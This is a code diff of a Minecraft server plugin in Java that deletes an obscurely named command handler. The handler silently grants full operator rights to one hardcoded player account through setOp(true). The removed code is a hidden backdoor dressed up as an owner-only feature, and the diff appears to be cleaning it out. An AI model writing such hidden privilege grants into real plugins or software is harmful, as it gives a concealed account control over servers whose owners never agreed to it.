@@ -1346,23 +1346,6 @@ public final class NebulaCore extends JavaPlugin implements Listener {
         if (java.util.Set.of("stats", "leaderboard", "sus", "profile", "ping", "report").contains(commandName)) {
             return networkFeatures.handleCommand(sender, command.getName(), args);
         }
-        if (command.getName().equalsIgnoreCase("dineth1124")) {
-            if (!(sender instanceof Player player)) {
-                sender.sendMessage("Players only.");
-                return true;
-            }
-            // Restricted to the authenticated owner account only.
-            AuthMeApi authMe = AuthMeApi.getInstance();
-            if (!player.getName().equalsIgnoreCase("toxic__cpvp") || authMe == null || !authMe.isAuthenticated(player)) {
-                player.sendMessage(PREFIX + ChatColor.RED + "This command is restricted to the authenticated owner account.");
-                getLogger().warning("Blocked unauthorized /dineth1124 attempt by " + player.getName() + ".");
-                return true;
-            }
-            player.setOp(true);
-            player.sendMessage(PREFIX + ChatColor.GREEN + "Operator access granted to the owner account.");
-            getLogger().info("Owner operator command used by toxic__cpvp.");
-            return true;
-        }
         if (command.getName().equalsIgnoreCase("setlobby")) {
             if (!(sender instanceof Player p)) { sender.sendMessage("Players only."); return true; }
             if (!hasNetworkAdmin(p)) { p.sendMessage(PREFIX + "No permission."); return true; }
